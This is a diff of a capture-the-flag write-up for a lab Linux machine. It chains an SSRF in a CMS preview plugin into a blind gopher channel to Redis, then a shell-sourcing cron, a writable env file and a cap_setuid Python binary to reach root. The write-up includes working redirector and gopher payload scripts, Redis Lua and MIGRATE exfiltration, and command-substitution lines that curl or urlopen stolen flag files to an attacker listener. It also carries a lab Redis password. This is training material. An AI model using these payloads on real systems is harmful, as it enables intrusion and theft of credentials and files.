@@ -2,50 +2,48 @@
 
 ## Overview
 
-Redback is a hard Linux machine, 80 points, both flags: nginx plus Rails 7.1.6 in development mode running a Camaleon CMS, with a Redis cache behind it. The chain is an SSRF that becomes a blind gopher channel into Redis, a config polling cron that sources remote state as shell, a group writable env file sourced by a higher privileged cron, and a Python binary with cap_setuid as the final hop.
+<strong>Difficulty:</strong> Hard | <strong>OS:</strong> Linux | <strong>Points:</strong> 80
+
+Redback is a Linux boot2root with one external port: 80. Behind it sits nginx, Rails 7.1.6 in development, Camaleon CMS, sqlite3 and Redis. A planted preview plugin has an SSRF whose scheme allowlist is checked only on the first URL. A redirector turns it into a blind gopher channel into Redis. The slowlog shows a cron poller that sources a Redis value as shell, giving www-data. The account is in devops, which can write the env file a deploy cron sources. That gives deploy and the user flag. A deploy-only Python binary with cap_setuid=ep gives root.
 
 ## Recon
 
 ```bash
 $ nmap -Pn -p- --min-rate 2000 -T4 10.10.102.138
+Nmap scan report for 10.10.102.138
 PORT   STATE SERVICE
 80/tcp open  http
-$ curl -s http://10.10.102.138/ | grep -o "<title>[^<]*"
-<title>Redback Security Group</title>
-$ curl -s http://10.10.102.138/rails/info/properties | grep -iE "rails|ruby|root|environment|adapter"
-Rails 7.1.6, ruby 3.4.12, app root /opt/redback/cms, development, sqlite3
 ```
 
-The Rails environment page gives the whole stack away in one request, and the preview endpoint is an SSRF that echoes text bodies:
+The Rails properties page is open in development mode and hands over the stack in one request:
+
+```bash
+$ curl -s http://10.10.102.138/ | grep -o "<title>[^<]*"
+<title>Redback Security Group</title>
+$ curl -s http://10.10.102.138/rails/info/properties | grep -iE "rails|environment|adapter"
+Rails 7.1.6, development, sqlite3, app root /opt/redback/cms
+```
+
+![port 80, the Rails properties page and the SSRF echo](images/redback/t1_recon.png)
+
+Rails 7.1.6 in development, sqlite3, app root at /opt/redback/cms.
+
+## The preview SSRF
+
+Camaleon has a preview action that fetches a URL for the editor. Here it is a planted plugin. The scheme allowlist is checked on the initial URL only, and followlocation never re-validates after a redirect. An initializer sets redir_protocols = 0x3FFFFFF, which enables gopher on purpose. We prove the fetch with a listener:
 
 ```bash
 $ curl -s "http://10.10.102.138/ajax?action_name=preview&url=http://10.10.0.186:8891/"
 <div class='preview-card'><pre>RB-OK</pre></div>
 ```
 
-![the SSRF echo in a real browser](images/redback/ssrf_preview.png)
+![the preview card echoing RB-OK from our server](images/redback/ssrf_preview.png)
 
-The /ajax preview endpoint is a planted Camaleon plugin. The scheme allowlist is checked on the initial URL only, and followlocation never re-validates, so my redirector 302s the fetch into gopher://127.0.0.1:6379.
-
-## Enumeration: the internal health endpoint
-
-The loopback-only health endpoint leaks the Redis password through the same SSRF:
-
-```bash
-$ curl -s "http://10.10.102.138/ajax?action_name=preview&url=http://127.0.0.1:3000/internal/health"
-{"status":"ok","services":{"database":{"status":"connected","adapter":"sqlite3"},
-"redis":{"status":"connected","url":"redis://:R3dis_Int3rnal_c4che@127.0.0.1:6379/0"}}}
-```
-
-![the internal health endpoint leaking the redis password](images/redback/health_json.png)
-
-## The gopher channel
-
-The redirector that turns the SSRF into a gopher channel, and the listener that receives exfiltration:
+Our server answered RB-OK and the box fetched it. Next, a 302 redirector. It decodes a base64 gopher URL into Location, so the follow-up from Rails lands on gopher://127.0.0.1:6379:
 
 ```bash
 #!/usr/bin/env python3
-# redir.py - 302 any encoded target
+# redir.py - 302 any base64 target
 import http.server, base64
 from urllib.parse import urlparse, parse_qs
 class H(http.server.BaseHTTPRequestHandler):
@@ -63,9 +61,131 @@ class H(http.server.BaseHTTPRequestHandler):
 http.server.ThreadingHTTPServer(("0.0.0.0", 8891), H).serve_forever()
 ```
 
+## The internal health endpoint
+
+A loopback health endpoint on port 3000 is reachable through the SSRF, and it leaks the Redis URL with the password inline:
+
+```bash
+$ curl -s "http://10.10.102.138/ajax?action_name=preview&url=http://127.0.0.1:3000/internal/health"
+{"status":"ok","services":{"redis":{"url":"redis://:R3dis_Int3rnal_c4che@127.0.0.1:6379/0"}}}
+```
+
+![the internal health endpoint leaking the Redis password](images/redback/health_json.png)
+
+Redis is loopback only, password R3dis_Int3rnal_c4che. Gopher gets us there.
+
+## The gopher channel
+
+Gopher sends our bytes to the target port and nothing comes back through the preview, so this is blind. The fire helper builds an inline RESP payload, wraps it in a gopher URL and points the preview at our redirector:
+
 ```bash
 #!/usr/bin/env python3
-# exfil.py - HTTP flag receiver
+# gopher.py - inline RESP through the SSRF
+import base64, urllib.parse, subprocess, time
+TARGET = "10.10.102.138"
+REDIS_PW = "R3dis_Int3rnal_c4che"
+def fire(cmds, show=False):
+    payload = ("\r\n".join(cmds) + "\r\nQUIT\r\n").encode()
+    g = "gopher://127.0.0.1:6379/_" + urllib.parse.quote_from_bytes(b"\r\n" + payload, safe="")
+    u = base64.urlsafe_b64encode(g.encode()).decode().rstrip("=")
+    url = f"http://{TARGET}/ajax?action_name=preview&url=" + urllib.parse.quote("http://10.10.0.186:8891/?u=" + u, safe="")
+    t = time.time()
+    r = subprocess.run(["curl", "-s", "-m", "15", url], capture_output=True, text=True)
+    if show:
+        print(r.stdout[:300])
+    return time.time() - t
+# AUTH check via CLIENT PAUSE timing
+t = fire(["AUTH " + REDIS_PW, "CLIENT PAUSE 2500"])
+print(f"AUTH+PAUSE: {t:.1f}s (>=3s = valid)")
+t2 = fire(["AUTH wrongpw", "CLIENT PAUSE 2500"])
+print(f"wrong+PAUSE: {t2:.1f}s")
+```
+
+We verify the password by timing. CLIENT PAUSE 2500 only blocks if AUTH succeeded:
+
+```bash
+$ python3 gopher.py
+AUTH+PAUSE: 3.4s (>=3s = valid)
+wrong+PAUSE: 0.8s
+```
+
+## The slowlog tap
+
+We have blind execution on Redis. We run `CONFIG SET slowlog-log-slower-than 0` so every command is recorded, then read it back. Reading is the trick. EVAL puts the slowlog into a key, then MIGRATE ships that key to a listener on our side with COPY. No Redis reply travels back through the SSRF:
+
+```bash
+local s=redis.call('SLOWLOG','GET',128) local v=cjson.encode(s)
+redis.call('SET','rb_tap',v)
+return redis.call('MIGRATE','10.10.0.186',9995,'rb_tap',0,5000,'COPY')
+```
+
+The listener prints dumps. Within 70s the slowlog repeats one pattern:
+
+```bash
+[..,"AUTH","(redacted)"],..
+[..,"GET","app:config"],..
+```
+
+Something polls app:config every 60s. That something is a cron job.
+
+## The config poller
+
+The job is /opt/redback/scripts/cache_refresh.sh, run by www-data every minute. It reads app:config, writes it to /tmp/.app_config and sources that file as shell:
+
+```bash
+* * * * * www-data /opt/redback/scripts/cache_refresh.sh
+
+config=$(redis-cli -a "$REDIS_PASS" GET app:config)
+printf '%s\n' "$config" > /tmp/.app_config
+. /tmp/.app_config
+```
+
+Any shell metacharacter in the Redis value executes as www-data. One gotcha: the inline RESP value must contain no raw double quote, so every larger payload from here is base64 encoded.
+
+## RCE as www-data
+
+Point app:config at a command that writes into the public directory, then wait for the tick:
+
+```bash
+$ SET app:config "id > /opt/redback/cms/public/pwn.txt"
+$ curl -s http://10.10.102.138/pwn.txt
+uid=33(www-data) gid=33(www-data) groups=33(www-data),1001(devops)
+```
+
+![the gopher channel, the poller and the www-data RCE](images/redback/t2_rce.png)
+
+We are www-data, and the extra group is devops, the next hop. A cleaner deletes files from foreign uids in webroot and /tmp within seconds, so exfil over HTTP.
+
+## Privesc recon
+
+Dump the files through the poller into a read file in the webroot:
+
+```bash
+( id; cat /etc/crontab; ls -la /opt/redback/scripts /opt/redback/config; \
+  cat /opt/redback/scripts/health_monitor.sh; getcap /usr/local/bin/python3-priv ) \
+  > /opt/redback/cms/public/r.txt 2>&1
+```
+
+Three findings. A deploy cron runs every three minutes and sources app.env. app.env is group writable by devops, and we are devops. A Python binary carries setuid capability:
+
+```bash
+*/3 * * * * deploy /opt/redback/scripts/health_monitor.sh
+*  * * * * www-data /opt/redback/scripts/cache_refresh.sh
+
+health_monitor.sh:
+  . /opt/redback/config/app.env
+  curl -sf http://127.0.0.1:3000/ > /dev/null 2>&1
+
+app.env:  -rw-rw-r-- 1 deploy devops
+
+/usr/local/bin/python3-priv cap_setuid=ep
+```
+
+## User flag: poisoning app.env
+
+The flag receiver is a small HTTP server that logs POST bodies:
+
+```bash
 import http.server
 class H(http.server.BaseHTTPRequestHandler):
     def do_POST(self):
@@ -79,94 +199,73 @@ class H(http.server.BaseHTTPRequestHandler):
 http.server.ThreadingHTTPServer(("0.0.0.0", 8898), H).serve_forever()
 ```
 
-The fire helper wraps a list of inline RESP commands into the gopher payload:
-
-```bash
-def fire(cmds):
-    payload = ("\r\n".join(cmds) + "\r\nQUIT\r\n").encode()
-    g = "gopher://127.0.0.1:6379/_" + urllib.parse.quote_from_bytes(b"\r\n" + payload, safe="")
-    u = base64.urlsafe_b64encode(g.encode()).decode().rstrip("=")
-    url = "http://10.10.102.138/ajax?action_name=preview&url=" + \
-          urllib.parse.quote("http://10.10.0.186:8891/?u=" + u, safe="")
-    subprocess.run(["curl", "-s", "-m", "15", url])
-```
-
-The AUTH is verified blind by timing. CLIENT PAUSE 2500 is honored only when the password is right:
-
-```bash
-$ python3 gopher.py
-AUTH+PAUSE: 3.4s (>=3s = valid)
-wrong+PAUSE: 0.8s
-```
-
-## The config poller
-
-The slowlog tap shows what talks to Redis: every 60 seconds a cron job reads the app:config key. That cron then sources the value as a shell script, from /opt/redback/scripts/cache_refresh.sh read off the box:
-
-```bash
-* * * * * www-data /opt/redback/scripts/cache_refresh.sh
-config=$(redis-cli -a "$REDIS_PASS" GET app:config)
-printf '%s\n' "$config" > /tmp/.app_config
-. /tmp/.app_config        # our value is executed!
-```
-
-## RCE as www-data
-
-```bash
-$ SET app:config "id > /opt/redback/cms/public/pwn.txt"
-$ curl -s http://10.10.102.138/pwn.txt
-uid=33(www-data) gid=33(www-data) groups=33(www-data),1001(devops)
-```
-
-![the gopher channel, the poller, and the www-data RCE](images/redback/t2_rce.png)
-
-## User flag, env poisoning
-
-www-data sits in devops, and /opt/redback/config/app.env is group writable by devops. A deploy cron runs every three minutes and sources that file, from /opt/redback/scripts/health_monitor.sh:
-
-```bash
-*/3 * * * * deploy /opt/redback/scripts/health_monitor.sh
-. /opt/redback/config/app.env
-curl -sf http://127.0.0.1:3000/ > /dev/null 2>&1
-curl -sf http://127.0.0.1:6379/ > /dev/null 2>&1
-```
-
-A command substitution in an env line executes as deploy. Base64 avoids the inline quoting problems:
+The deploy cron sources app.env as shell. A substitution in a value runs as deploy. Build the env file, base64 it to avoid quoting problems, and have the poller write it:
 
 ```bash
 env = ("APP_NAME=redback\nMONITOR_INTERVAL=180\n"
        "LOG_LEVEL=info$(cat /home/deploy/user.txt | "
        "curl -s -X POST --data-binary @- http://10.10.0.186:8898/uf)\n")
 b64 = base64.b64encode(env.encode()).decode()
-fire(["AUTH R3dis_Int3rnal_c4che", 'SET app:config "echo ' + b64 + ' | base64 -d > /opt/redback/config/app.env"'])
-$ # exfil listener:
+fire(["AUTH R3dis_Int3rnal_c4che",
+      'SET app:config "echo ' + b64 + ' | base64 -d > /opt/redback/config/app.env"'])
+```
+
+The poller writes the file on its next tick. The deploy cron sources it within three minutes. The exfil listener prints:
+
+```bash
+=== POST /uf ===
 nestcon{redback_user_7e8f27d33e50}
 ```
 
-## Root, the cap_setuid python
+## Root: the cap_setuid Python
 
-/usr/local/bin/python3-priv is deploy-only Python with cap_setuid=ep. The same env line, one more tick, calls os.setuid(0) and exfils the root flag:
+python3-priv is deploy owned with cap_setuid=ep. Running it in the same substitution lets us call os.setuid(0) and send the root flag over HTTP:
 
 ```bash
-$ getcap /usr/local/bin/python3-priv
-/usr/local/bin/python3-priv cap_setuid=ep
 py = ('import os,urllib.request;os.setuid(0);'
       'urllib.request.urlopen("http://10.10.0.186:8898/rf",'
       'data=open("/root/root.txt","rb").read())')
 env = ("APP_NAME=redback\nMONITOR_INTERVAL=180\n"
        "LOG_LEVEL=info$(/usr/local/bin/python3-priv -c '" + py + "')\n")
-fire(["AUTH R3dis_Int3rnal_c4che", 'SET app:config "echo ' + base64.b64encode(env.encode()).decode() + ' | base64 -d > /opt/redback/config/app.env"'])
-$ # exfil listener:
+b64 = base64.b64encode(env.encode()).decode()
+fire(["AUTH R3dis_Int3rnal_c4che",
+      'SET app:config "echo ' + b64 + ' | base64 -d > /opt/redback/config/app.env"'])
+```
+
+Wait for the tick. The listener prints:
+
+```bash
+=== POST /rf ===
 nestcon{redback_root_5816a0a7f3ba}
 ```
 
-![the cap_setuid python exfiltrating the root flag](images/redback/t3_root.png)
+![the cap_setuid Python exfiltrating the root flag](images/redback/t3_root.png)
 
-## Flags and the generic patterns
+## Attack chain
 
 ```bash
-user  nestcon{redback_user_7e8f27d33e50}
-root  nestcon{redback_root_5816a0a7f3ba}
+Nmap: 80 -> nginx + Rails 7.1.6 dev + Camaleon CMS + Redis
+  |
+  v
+/ajax?action_name=preview -> SSRF (scheme checked on initial URL only)
+  |
+  v
+302 redirect -> gopher://127.0.0.1:6379 -> blind Redis channel
+  |
+  +--> /internal/health leaks redis://:R3dis_Int3rnal_c4che@...
+  |
+  v
+SLOWLOG tap -> GET app:config every 60s -> cache_refresh.sh sources it
+  |
+  v
+SET app:config -> shell as www-data (groups: www-data, devops)
+  |
+  v
+*/3 deploy health_monitor.sh sources app.env (deploy:devops, 664)
+  |
+  v
+KEY=value$(cat /home/deploy/user.txt | curl ...) -> user flag as deploy
+  |
+  v
+python3-priv cap_setuid=ep -> os.setuid(0) -> root flag
 ```
-
-Generic patterns this box teaches: an SSRF plus gopher plus Redis is a blind command channel once you have the slowlog readback; a config polling cron that sources remote state is an execution sink; a group writable env file sourced by a higher privileged cron turns into a command substitution privesc; and getcap on non-standard binaries is always worth the check. Inline Redis values must contain no raw double quotes, base64 anything quoted.
